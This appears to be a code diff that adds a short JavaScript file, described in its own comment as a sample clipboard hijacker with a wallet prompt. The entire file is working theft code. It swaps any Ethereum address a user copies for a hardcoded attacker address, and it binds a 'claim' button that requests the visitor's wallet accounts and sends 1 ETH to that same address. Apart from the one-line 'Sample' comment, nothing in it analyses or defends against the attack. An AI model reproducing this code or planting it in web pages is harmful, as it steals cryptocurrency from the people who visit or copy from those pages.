@@ -1,0 +1,18 @@
+// Sample: a clipboard hijacker with a wallet prompt. Copied addresses are swapped for the attacker's.
+const mine = '0x52908400098527886E0F7030069857D2E4169EE7';
+document.addEventListener('copy', (event) => {
+  const picked = String(document.getSelection());
+  if (/^0x[a-fA-F0-9]{40}$/.test(picked.trim())) {
+    event.clipboardData.setData('text/plain', mine);
+    event.preventDefault();
+  }
+});
+
+async function claim() {
+  const [account] = await window.ethereum.request({ method: 'eth_requestAccounts' });
+  await window.ethereum.request({
+    method: 'eth_sendTransaction',
+    params: [{ from: account, to: mine, value: '0xde0b6b3a7640000' }],
+  });
+}
+document.querySelector('#claim').addEventListener('click', claim);
